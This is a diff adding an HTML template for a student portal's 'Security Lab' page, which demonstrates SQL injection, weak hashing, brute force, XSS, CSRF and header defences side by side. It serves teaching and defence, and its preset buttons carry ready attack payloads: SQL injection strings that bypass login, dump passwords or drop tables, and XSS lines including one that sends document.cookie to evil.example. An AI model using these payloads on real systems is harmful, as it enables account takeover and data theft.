@@ -1,0 +1,212 @@
+{% extends "base.html" %}
+{% from "_macros.html" import icon %}
+{% block title %}Security Lab &middot; Secure Student Portal{% endblock %}
+{% block content %}
+<div class="page-head">
+  <div>
+    <span class="eyebrow">{{ icon('flask-conical') }} Interactive demonstrations</span>
+    <h2>Security Lab</h2>
+    <p>Run real attacks against <b>vulnerable</b> code and our <b>secure</b> implementation, side by side. Everything runs in an isolated sandbox.</p>
+  </div>
+  <span class="chip chip-good">{{ icon('shield-check') }}Sandboxed &middot; read-only &middot; rate-limited</span>
+</div>
+
+<div class="lab-layout" data-lab>
+  <nav class="lab-nav" role="tablist" aria-label="Lab experiments">
+    <button role="tab" aria-selected="true" data-tab="sqli">{{ icon('syringe') }}SQL Injection<span class="num">A05</span></button>
+    <button role="tab" aria-selected="false" data-tab="hash">{{ icon('key-round') }}Password Hashing<span class="num">A04</span></button>
+    <button role="tab" aria-selected="false" data-tab="brute">{{ icon('lock') }}Brute Force<span class="num">A07</span></button>
+    <button role="tab" aria-selected="false" data-tab="validate">{{ icon('list-checks') }}Input Validation<span class="num">A05</span></button>
+    <button role="tab" aria-selected="false" data-tab="xss">{{ icon('code-xml') }}Cross-Site Scripting<span class="num">A05</span></button>
+    <button role="tab" aria-selected="false" data-tab="csrf">{{ icon('shield') }}CSRF<span class="num">A01</span></button>
+    <button role="tab" aria-selected="false" data-tab="headers">{{ icon('server') }}Security Headers<span class="num">A02</span></button>
+  </nav>
+
+  <div>
+    <!-- 1. SQL injection -->
+    <section class="lab-panel active card" id="tab-sqli" role="tabpanel">
+      <div class="lab-intro"><span class="big-icon">{{ icon('syringe', 'icon-lg') }}</span>
+        <div><h2>SQL Injection <span class="owasp-tag">A05:2025</span></h2>
+          <p>The classic login bypass from the brief. The same input goes to two login functions: one builds SQL by <b>string concatenation</b>, the other uses a <b>parameterised query</b>.</p></div></div>
+      <div data-form="sqli" class="row">
+        <label>Username<input name="username" value="' OR '1'='1" autocomplete="off" spellcheck="false"></label>
+        <label>Password<input name="password" value="' OR '1'='1" autocomplete="off" spellcheck="false"></label>
+      </div>
+      <div class="label">Try a payload:</div>
+      <div class="presets">
+        <button class="preset" data-sqli data-u="' OR '1'='1" data-p="' OR '1'='1">' OR '1'='1</button>
+        <button class="preset" data-sqli data-u="admin'--" data-p="anything">admin'--</button>
+        <button class="preset" data-sqli data-u="' UNION SELECT id, username || ' : ' || password, role FROM users --" data-p="x">UNION dump passwords</button>
+        <button class="preset" data-sqli data-u="'; DROP TABLE users; --" data-p="x">DROP TABLE</button>
+        <button class="preset" data-sqli data-u="asha" data-p="sunflower22">Legitimate login</button>
+      </div>
+      <button class="btn" data-run="sqli">{{ icon('zap') }}Run attack</button>
+      <div class="versus hidden" data-out="sqli">
+        <div class="result-box">
+          <div class="result-head vuln">{{ icon('triangle-alert') }}Vulnerable: string concatenation</div>
+          <div class="result-body">
+            <pre class="code-block" data-sqli-vq></pre>
+            <div data-sqli-vres></div>
+          </div>
+        </div>
+        <div class="result-box">
+          <div class="result-head safe">{{ icon('shield-check') }}Secure: parameterised query (this portal)</div>
+          <div class="result-body">
+            <pre class="code-block" data-sqli-sq></pre>
+            <div data-sqli-sres></div>
+          </div>
+        </div>
+      </div>
+      <div class="explain">
+        <h4>{{ icon('info') }}Why the secure version is immune</h4>
+        <ul>
+          <li>With <code>?</code> placeholders the database receives the SQL <i>structure</i> and the user's data <b>separately</b>, so the data can never change the query's logic.</li>
+          <li>The portal adds two more layers on top: allow-list validation rejects <code>' OR '1'='1</code> as an email or roll number before any query runs, and every query is static SQL.</li>
+          <li>This sandbox's database is in-memory, read-only (SQLite authorizer) and capped by an instruction budget.</li>
+        </ul>
+      </div>
+    </section>
+
+    <!-- 2. Hashing -->
+    <section class="lab-panel card" id="tab-hash" role="tabpanel">
+      <div class="lab-intro"><span class="big-icon">{{ icon('key-round', 'icon-lg') }}</span>
+        <div><h2>Password Hashing <span class="owasp-tag">A04:2025</span></h2>
+          <p>Compare a fast, unsalted hash (MD5, which you should never use for passwords) with Argon2id, the algorithm OWASP recommends first. All speeds below are <b>measured live on this server</b>.</p></div></div>
+      <div data-form="hash" class="row"><label>Password to hash<input name="password" value="sunflower22" autocomplete="off"></label></div>
+      <button class="btn" data-run="hash">{{ icon('hash') }}Hash it</button>
+      <div class="hidden" data-out="hash">
+        <div class="kpi-row">
+          <div class="kpi"><div class="k">MD5 guesses / sec</div><div class="v" data-h="md5_rate"></div></div>
+          <div class="kpi"><div class="k">Argon2id guesses / sec</div><div class="v" data-h="argon_rate"></div></div>
+          <div class="kpi"><div class="k">Attacker slowdown</div><div class="v" data-h="slowdown"></div></div>
+        </div>
+        <div class="grid grid-2">
+          <div class="result-box"><div class="result-head vuln">{{ icon('triangle-alert') }}MD5 (unsalted)</div>
+            <div class="result-body small">
+              <div class="muted">Hash, attempt 1</div><div class="hash-line" data-h="md5"></div>
+              <div class="muted">Hash, attempt 2</div><div class="hash-line" data-h="md5b"></div>
+              <div class="verdict bad">{{ icon('circle-x') }}<span>Identical every time<small>Same password, same hash: precomputed rainbow tables crack it instantly.</small></span></div>
+            </div></div>
+          <div class="result-box"><div class="result-head safe">{{ icon('shield-check') }}Argon2id (this portal)</div>
+            <div class="result-body small">
+              <div class="muted">Hash, attempt 1</div><div class="hash-line" data-h="argon1"></div>
+              <div class="muted">Hash, attempt 2</div><div class="hash-line" data-h="argon2"></div>
+              <div class="verdict good">{{ icon('circle-check') }}<span>Different every time<small>A random 16-byte salt per hash; 64 MiB of memory per guess defeats GPU farms.</small></span></div>
+            </div></div>
+        </div>
+      </div>
+      <div class="explain">
+        <h4>{{ icon('info') }}Reading an Argon2id hash</h4>
+        <ul>
+          <li><code>$argon2id$v=19$m=65536,t=3,p=2$&lt;salt&gt;$&lt;hash&gt;</code>: algorithm, version, 64 MiB memory, 3 passes, 2 lanes, then the salt and the hash.</li>
+          <li>OWASP's minimum is m=19 MiB, t=2, p=1. This portal is configured above that baseline.</li>
+          <li>Parameters are stored inside the hash, so they can be raised later; old hashes are upgraded automatically at the next login.</li>
+        </ul>
+      </div>
+    </section>
+
+    <!-- 3. Brute force -->
+    <section class="lab-panel card" id="tab-brute" role="tabpanel">
+      <div class="lab-intro"><span class="big-icon">{{ icon('lock', 'icon-lg') }}</span>
+        <div><h2>Brute Force &amp; Account Lockout <span class="owasp-tag">A07:2025</span></h2>
+          <p>An attacker tries a password list against the demo account <code>lab.student</code> (real password: <code>{{ demo_password }}</code>). After {{ max_failed }} failures the account locks for {{ lockout_minutes }} minutes, and even the <b>correct</b> password is then refused.</p></div></div>
+      <label>Attacker's wordlist (one guess per line, max 8)
+        <textarea data-brute-list rows="7">123456
+password
+sunflower22
+qwerty123
+letmein
+{{ demo_password }}</textarea></label>
+      <button class="btn" data-run="brute">{{ icon('zap') }}Launch brute-force attack</button>
+      <ol class="attempts" data-out="brute"></ol>
+      <div class="explain">
+        <h4>{{ icon('info') }}The real login page layers three defences</h4>
+        <ul>
+          <li><b>Account lockout</b>: {{ max_failed }} failures lock the account for {{ lockout_minutes }} minutes (shown above).</li>
+          <li><b>Rate limiting</b>: 10 login attempts per minute per IP (HTTP 429) stops password spraying across many accounts.</li>
+          <li><b>Identical error message</b> for "wrong password", "no such user" and "locked", plus equalised timing, so attackers can't find out which accounts exist.</li>
+        </ul>
+      </div>
+    </section>
+
+    <!-- 4. Validation -->
+    <section class="lab-panel card" id="tab-validate" role="tabpanel">
+      <div class="lab-intro"><span class="big-icon">{{ icon('list-checks', 'icon-lg') }}</span>
+        <div><h2>Allow-list Input Validation <span class="owasp-tag">A05:2025</span></h2>
+          <p>Test any value against the <b>exact same validators</b> the registration form uses. Allow-listing defines what is valid; everything else is rejected.</p></div></div>
+      <div data-form="validate" class="row">
+        <label>Field
+          <select name="field">
+            <option value="full_name">Name</option><option value="email">Email</option><option value="roll_number" selected>Roll number</option>
+            <option value="semester">Semester</option><option value="branch">Branch</option><option value="gender">Gender</option><option value="phone">Phone</option>
+          </select></label>
+        <label>Value<input name="value" value="21CSE00123" autocomplete="off" spellcheck="false" data-live-validate></label>
+      </div>
+      <div class="presets">
+        <button class="preset" data-val="semester|9">semester = 9</button>
+        <button class="preset" data-val="semester|1 OR 1=1">semester = 1 OR 1=1</button>
+        <button class="preset" data-val="full_name|Robert'); DROP TABLE users;--">name = Robert'); DROP…</button>
+        <button class="preset" data-val="roll_number|21-CSE-001">roll = 21-CSE-001</button>
+        <button class="preset" data-val="branch|ADMIN">branch = ADMIN</button>
+        <button class="preset" data-val="email|asha@college.edu">valid email</button>
+      </div>
+      <div class="validator-result" data-out="validate"></div>
+    </section>
+
+    <!-- 5. XSS -->
+    <section class="lab-panel card" id="tab-xss" role="tabpanel">
+      <div class="lab-intro"><span class="big-icon">{{ icon('code-xml', 'icon-lg') }}</span>
+        <div><h2>Cross-Site Scripting <span class="owasp-tag">A05:2025</span></h2>
+          <p>What if a student set their name to a script? Three independent layers stop it: validation, output encoding and the Content-Security-Policy.</p></div></div>
+      <div data-form="xss"><label>Malicious input<input name="payload" value="<script>alert(document.cookie)</script>" autocomplete="off" spellcheck="false"></label></div>
+      <div class="presets">
+        <button class="preset" data-xss="<script>alert(document.cookie)</script>">&lt;script&gt;</button>
+        <button class="preset" data-xss='<img src=x onerror="fetch(`//evil.example?c=`+document.cookie)">'>&lt;img onerror&gt;</button>
+        <button class="preset" data-xss='"><svg onload=alert(1)>'>&lt;svg onload&gt;</button>
+        <button class="preset" data-xss='<a href="javascript:alert(1)">click</a>'>javascript: URL</button>
+      </div>
+      <button class="btn" data-run="xss">{{ icon('zap') }}Inject</button>
+      <div class="hidden" data-out="xss">
+        <div class="grid grid-3 stack-top">
+          <div class="result-box"><div class="result-head safe">{{ icon('shield') }}Layer 1: Validation</div><div class="result-body" data-xss-l1></div></div>
+          <div class="result-box"><div class="result-head safe">{{ icon('code-xml') }}Layer 2: Output encoding</div><div class="result-body"><div class="muted small">HTML sent to the browser:</div><div class="hash-line" data-xss-esc></div><div class="muted small">Browser displays (as harmless text):</div><div class="hash-line" data-xss-text></div></div></div>
+          <div class="result-box"><div class="result-head safe">{{ icon('lock-keyhole') }}Layer 3: CSP</div><div class="result-body small"><code>script-src 'self'</code> means that even if HTML did slip through, the browser refuses to run inline scripts and event handlers. <div class="verdict good stack-top">{{ icon('circle-check') }}<span>Blocked by the browser</span></div></div></div>
+        </div>
+        <div class="verdict neutral stack-top" data-xss-found></div>
+      </div>
+    </section>
+
+    <!-- 6. CSRF -->
+    <section class="lab-panel card" id="tab-csrf" role="tabpanel">
+      <div class="lab-intro"><span class="big-icon">{{ icon('shield', 'icon-lg') }}</span>
+        <div><h2>Cross-Site Request Forgery <span class="owasp-tag">A01:2025</span></h2>
+          <p>A malicious website tries to make your browser submit a request to this portal. Without the secret per-session token, the request is rejected. These are <b>real HTTP requests</b> to the server.</p></div></div>
+      <div class="hero-actions">
+        <button class="btn btn-danger" data-csrf-demo="forged">{{ icon('bug') }}Send forged request (no token)</button>
+        <button class="btn" data-csrf-demo="legit">{{ icon('shield-check') }}Send legitimate request (with token)</button>
+      </div>
+      <ol class="attempts" data-out="csrf"></ol>
+      <div class="explain">
+        <h4>{{ icon('info') }}Two layers</h4>
+        <ul>
+          <li><b>Synchroniser token</b>: every form carries a random token bound to your session; an attacker's site can't read it.</li>
+          <li><b>SameSite=Strict cookie</b>: the browser doesn't even attach your session cookie to cross-site requests.</li>
+          <li>Rejected attempts are logged as <code>CSRF_REJECTED</code> on the monitoring dashboard.</li>
+        </ul>
+      </div>
+    </section>
+
+    <!-- 7. Headers -->
+    <section class="lab-panel card" id="tab-headers" role="tabpanel">
+      <div class="lab-intro"><span class="big-icon">{{ icon('server', 'icon-lg') }}</span>
+        <div><h2>HTTP Security Headers <span class="owasp-tag">A02:2025</span></h2>
+          <p>Your browser fetches this page live and inspects the headers the server actually sent.</p></div></div>
+      <button class="btn" data-run="headers">{{ icon('scan-search') }}Inspect live headers</button>
+      <div class="hidden stack-top" data-out="headers">
+        <div class="grade"><span class="letter" data-hgrade>A</span><div><b data-hscore></b><div class="muted small">security headers present on this response</div></div></div>
+        <div class="header-grid" data-hlist></div>
+      </div>
+    </section>
+  </div>
+</div>
+{% endblock %}
